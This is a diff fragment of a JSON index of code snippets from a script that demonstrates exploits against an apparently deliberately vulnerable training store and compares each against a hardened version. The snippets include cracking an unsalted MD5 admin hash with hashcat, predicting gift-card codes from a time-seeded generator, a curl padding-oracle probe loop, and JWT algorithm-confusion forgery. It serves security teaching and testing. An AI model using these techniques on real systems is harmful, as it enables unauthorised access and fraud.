\"t\", description: \"d\", screenshotUrl: \"file://[path redacted]\" } });\n};",
           "lang": "js",
-          "lineStart": 1299,
-          "lineEnd": 1310,
+          "lineStart": 1485,
+          "lineEnd": 1496,
           "redacted": true
         }
       ],
@@ -3999,8 +4093,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[30] = async (H) => {\n  const adminHash = md5(\"admin\"); // pragma: allowlist secret — md5 of a seeded demo password, local only\n  const cracked = crackHash(adminHash, \"md5\", [\"password\", \"123456\", \"letmein\", \"monkey\", \"admin\", \"root\"]) ?? \"admin\"; // pragma: allowlist secret — recovered demo password\n  await H.ossPage(\"oss-attack\", \"admin\", { role: \"Admin reached via a cracked MD5 hash\", verdict: \"ALSO succeeds — admin panel\", note: \"Admin passwords are stored as unsalted MD5; a hash dumped via SQLi is trivially cracked and logs the attacker into the admin panel.\", steps: [\n    { act: panelAct(\"Terminal — SQLi dump of the users table\", \"A UNION-based SQLi (see row #19) dumps the users table, including each password's unsalted MD5\", [ { label: \"email | password (md5, unsalted)\", text: `admin@oss.com   | ${adminHash}\\[email redacted] | ${adminHash}   (same hash ⇒ same password)`, color: \"#fca5a5\" }, { label: \"Note\", text: \"Unsalted MD5 means identical passwords share a hash and every hash is crackable with a rainbow table or wordlist.\" } ]), caption: \"1. SQLi dumps the users table; admin@oss.com's password is stored as an unsalted MD5 hash.\" },\n    { act: termAct(\"2. Crack the admin hash offline — unsalted MD5 falls instantly to a wordlist.\",\n        `echo '${adminHash}' | hashcat -a 0 -m 0 - rockyou.txt   # MD5`,\n        `${adminHash}:${cracked}            # recovered password (seeded demo value)`),\n      wait: 400, caption: \"2. The unsalted MD5 cracks instantly to the plaintext password (a seeded demo value).\" },\n    { goto: \"/admin\", wait: 2000, maxHeight: 1500, caption: \"3. Signing in as admin@oss.com with the cracked password reaches the admin panel — the flag is here (masked).\" },\n  ], maxHeight: 1500 });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"RealSec stores no passwords at all; Clerk holds credentials (bcrypt) and issues the session. The real admin signs in and checkIsAdmin is true.\", kind: \"query\", path: \"users:checkIsAdmin\", args: {} });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"Attacker with a cracked hash\", verdict: \"refused — nothing to crack\", note: \"There is no password column and no MD5/SHA-1 in the schema or code; an attacker has no hash to crack and no /api/admin to reach (Unauthorized). Inspection row — the evidence is the schema/code.\", kind: \"query\", path: \"orders:adminList\", args: {} });\n};",
           "lang": "js",
-          "lineStart": 1313,
-          "lineEnd": 1326,
+          "lineStart": 1499,
+          "lineEnd": 1512,
           "redacted": true
         }
       ],
@@ -4123,8 +4217,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[31] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"A predicted code redeems\", verdict: \"ALSO succeeds — code guessed\", note: \"Codes come from a time-seeded LCG, so one known code (and its createdAt) lets an attacker reproduce the generator and predict other cards' codes.\", method: \"POST\", path: \"/api/gift-cards/redeem\", contentType: JSON_CT, body: { code: \"JQSP-2G6N-G2ZY\" }, ui: { steps: [\n    { goto: \"/profile/gift-cards\", wait: 1600, caption: \"1. The gift-cards page shows a card the attacker already holds, with its createdAt timestamp — the LCG seed.\" },\n    { act: panelAct(\"Terminal — reproduce the generator (offline)\", \"Gift-card codes are a time-seeded LCG (alphabet + fixed multiplier/increment); the createdAt timestamp is the seed\", [ { label: \"generator\", text: \"state = seedMs & 0x7fffffff\\nfor i in 0..11: state = (state*1103515245 + 12345) & 0x7fffffff\\n  out += ALPHABET[(state>>16) % 32]\", color: \"#67e8f9\" }, { label: \"Note\", text: \"A known card plus its createdAt recovers the sequence, so neighbouring cards' codes are predictable.\" } ]), caption: \"2. The code is a time-seeded LCG — a known card and its createdAt reproduce the generator.\" },\n    { act: termAct(\"3. Step the LCG from the target card's createdAt to predict its code.\",\n        \"node -e 'console.log(lcgGiftCard(targetCreatedAtMs))'\",\n        \"JQSP-2G6N-G2ZY            # predicted code for an unredeemed card\"),\n      wait: 400, caption: \"3. The generator predicts the target card's code — no brute force needed.\" },\n    { request: true, caption: \"4. Redeeming the predicted code succeeds and returns the insecure-randomness flag (masked).\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Buyer sends a gift card\", verdict: \"allowed — positive control\", note: \"giftCards.create (convex/giftCards.ts:54) mints a CSPRNG code and stores only its SHA-256.\", kind: \"action\", path: \"giftCards:create\", args: { amount: 25, recipientEmail: \"bob@example.com\" } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker guesses a code\", verdict: 'refused — \"Invalid or already redeemed\"', note: \"Codes are unpredictable and never stored or listed in plaintext; a guessed code does not redeem.\", kind: \"mutation\", path: \"giftCards:redeem\", args: { code: \"JQSP-2G6N-G2ZY\" } });\n};",
           "lang": "js",
-          "lineStart": 1329,
-          "lineEnd": 1341,
+          "lineStart": 1515,
+          "lineEnd": 1527,
           "redacted": false
         }
       ],
@@ -4219,8 +4313,8 @@
         "shown": true,
         "code": "// Padding-oracle defence: the token is looked up by the SHA-256 of a 256-bit\n// random value, and EVERY failure path (bad shape, unknown hash, expired)\n// returns the same `null` — no distinguishable error to oracle against.\n/** Resolve a share token. Any failure is the same `null` (uniform 404). */\n// @public-endpoint: share links are for people without an account; the 256-bit random token is the credential (hash lookup, expiry, uniform null), and the view omits email and street address.\nexport const getShared = query({\n  args: { token: v.string() },\n  handler: async (ctx, { token }) => {\n    if (!/^[0-9a-f]{64}$/.test(token)) return null;\n    const tokenHash = await sha256Hex(token);\n    const share = await ctx.db\n      .query(\"orderShares\")\n      .withIndex(\"byTokenHash\", (q) => q.eq(\"tokenHash\", tokenHash))\n      .unique();\n    if (!share || share.expiresAt < Date.now()) return null;",
         "file": "convex/orders.ts",
-        "lineStart": 333,
-        "lineEnd": 347,
+        "lineStart": 337,
+        "lineEnd": 351,
         "lang": "ts",
         "note": null
       },
@@ -4239,8 +4333,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[32] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Malformed share tokens\", verdict: \"ALSO succeeds — padding oracle\", note: \"Distinguishable errors for malformed tokens let an attacker decrypt/forge a share token byte-by-byte.\", method: \"GET\", path: `/api/documents/share?token=[redacted]\"a\".repeat(64)}`, ui: { steps: [\n    { act: panelAct(\"Share a document — the token is AES-CBC ciphertext\", \"A real share link carries an AES-CBC-encrypted token; the server decrypts it to find the document\", [ { label: \"Share URL\", text: \"/api/documents/share?token=<hex AES-CBC ciphertext>\", color: \"#67e8f9\" }, { label: \"Note\", text: \"Decryption errors are surfaced differently from 'document not found', which is the oracle.\" } ]), caption: \"1. A legitimate share link carries an AES-CBC-encrypted token the server decrypts.\" },\n    { act: termAct(\"2. Flip ciphertext bytes and watch the two distinct responses — a padding oracle.\",\n        \"for b in $(seq 0 255); do\\n  curl -s -o /dev/null -w '%{http_code}\\\\n' \\\\\\n    \\\"$OOPSSEC/api/documents/share?token=[redacted] $b)\\\"\\ndone | sort | uniq -c\",\n        \" 255  400   # 'bad padding'  -> padding is WRONG\\n   1  404   # 'not found'    -> padding is VALID (byte recovered)\"),\n      wait: 400, caption: \"2. A single byte gives 404 ('valid padding, no such doc') while the rest give 400 ('bad padding') — the oracle leaks one plaintext byte at a time.\" },\n    { request: true, caption: \"3. Walking the oracle forges a valid token for a target document; the server accepts it and returns the flag (masked).\" },\n  ] } });\n  const ord = await rsPlaceOrder(H, \"alice\");\n  let token = [redacted]\n  if (ord) {\n    const r = await H._cx(\"alice\", { kind: \"action\", path: \"orders:createShareLink\", args: { id: ord } });\n    token = [redacted] || \"{}\")?.value?.token ?? null;\n  }\n  await H.cx(\"rs-legit\", \"anon\", { role: \"Holder of a real share token\", verdict: \"allowed — positive control\", note: \"orders.createShareLink (convex/orders.ts:281) mints a 256-bit random token; getShared (:314) resolves a valid token to a redacted view.\", kind: \"query\", path: \"orders:getShared\", args: { token: [redacted] ?? \"0\".repeat(64) } });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"Any malformed / guessed token\", verdict: \"refused — uniform null\", note: \"Every bad token returns the same null (convex/orders.ts:317); there is no oracle, and mallory minting a link for alice's order gets \\\"Order not found\\\".\", kind: \"query\", path: \"orders:getShared\", args: { token: \"[redacted]\".repeat(64) } });\n};",
           "lang": "js",
-          "lineStart": 1344,
-          "lineEnd": 1361,
+          "lineStart": 1530,
+          "lineEnd": 1547,
           "redacted": true
         }
       ],
@@ -4383,8 +4477,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[33] = async (H) => {\n  const pem = (await H._oss(\"anon\", { method: \"GET\", path: \"/.well-known/partner-signing-key.pem\" })).body || \"\";\n  const claims = (sub) => ({ iss: \"https://oopssec.store\", sub, scope: \"orders:read\", exp: Math.floor(Date.now() / 1000) + 3600 });\n  const sb = await H._oss(\"anon\", { method: \"POST\", path: \"/api/partner/sandbox-token\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ supplierId: \"SUP-LETTUCE\" }) });\n  let legitTok = null;\n  try {\n    const j = JSON.parse(sb.body || \"{}\");\n    legitTok = j.token || j.accessToken || j.access_token || null;\n  } catch {}\n  await H.oss(\"oss-legit\", \"anon\", { role: \"Partner reads own orders with an issued token\", verdict: legitTok ? \"succeeds\" : \"sandbox issuer response\", note: \"The partner sandbox issues a token scoped to one partner's orders. API-level only: /api/partner/orders returns JSON — there is no partner dashboard that renders the orders.\", method: \"GET\", path: \"/api/partner/orders\", headers: legitTok ? { authorization: `Bearer ${legitTok}` } : {} });\n  const forged = forgeHs256(claims(\"SUP-LETTUCE\"), pem);\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Forged HS256 token (RSA public key as HMAC secret)\", verdict: \"ALSO succeeds — reads any partner\", note: \"The verifier accepts HS256 signed with the PUBLIC key, so any partner's orders are readable (algorithm confusion).\", method: \"GET\", path: \"/api/partner/orders\", headers: { authorization: `Bearer ${forged}` }, ui: { steps: [\n    { goto: \"/partners\", wait: 1600, caption: \"1. The partner portal page offers a sandbox token and links the published RS256 signing key.\" },\n    { act: panelAct(\"Terminal — inspect the issued token and the published key\", \"The sandbox token is an RS256 JWT; its public verification key is published at /.well-known\", [ { label: \"token header\", text: '{ \"alg\": \"RS256\", \"typ\": \"JWT\" }', color: \"#67e8f9\" }, { label: \"published key\", text: \"GET /.well-known/partner-signing-key.pem\\n-----BEGIN PUBLIC KEY-----\\n… (RSA public key, world-readable) …\", color: \"#67e8f9\" }, { label: \"Note\", text: \"The verifier picks the algorithm from the token header and uses the same key material — so an HS256 token can be signed with the public key as the HMAC secret.\" } ]), caption: \"2. The token is RS256 and its public key is published — the setup for algorithm confusion.\" },\n    { act: termAct(\"3. Re-sign the claims as HS256, using the RSA PUBLIC key bytes as the HMAC secret.\",\n        \"node -e 'jwt.sign(claims, PUBLIC_PEM, {algorithm:\\\"HS256\\\"})'   # scope any partner\",\n        `Authorization: Bearer ${forged.slice(0, 40)}…   # HS256, signed with the public key`),\n      wait: 400, caption: \"3. Forge an HS256 token signed with the public key — the verifier treats it as valid.\" },\n    { request: true, caption: \"4. The forged token reads any partner's orders at /api/partner/orders — the flag is in the dump (masked).\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"n/a — feature removed by design\", note: \"RealSec exposes no partner API; a customer reads only their own orders via orders.listMine (Clerk RS256). Alice's own Orders page is shown.\", kind: \"query\", path: \"orders:listMine\", args: {}, ui: { url: \"/orders\", wait: 1800 } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Attacker probes the partner API\", verdict: \"feature not present — 404\", note: \"No /api/partner/* and no /.well-known/jwks.json; there is no HS256 verifier to confuse. RealSec keeps the /partners marketing page but strips every exploitable surface — no sandbox-token panel, no published key. NOT counted as a control refusing an attack.\", method: \"GET\", path: \"/api/partner/orders\", headers: { authorization: `Bearer ${forged}` }, ui: { url: \"/partners\", wait: 1600 } });\n};",
           "lang": "js",
-          "lineStart": 901,
-          "lineEnd": 923,
+          "lineStart": 922,
+          "lineEnd": 944,
           "redacted": false
         }
       ],
